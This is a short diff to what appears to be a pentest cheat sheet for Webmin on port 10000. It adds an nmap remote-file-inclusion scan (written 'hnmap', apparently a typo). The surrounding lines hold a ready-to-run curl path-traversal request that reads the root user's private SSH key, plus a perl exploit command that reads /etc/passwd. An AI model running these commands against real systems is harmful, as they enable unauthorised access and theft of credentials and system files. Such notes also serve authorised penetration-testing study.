@@ -24,6 +24,9 @@
 
 * `curl http://victim_ip:10000//unauthenticated/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/root/.ssh/id_rsa`
 
+## Search RFI
+* hnmap -Pn -n -sV --script http-rfi-spider.nse victim_ip  
+
 Ref:
 * https://www.exploit-db.com/exploits/2017
 * perl webmin.pl victim_ip 10000 /etc/passwd 0
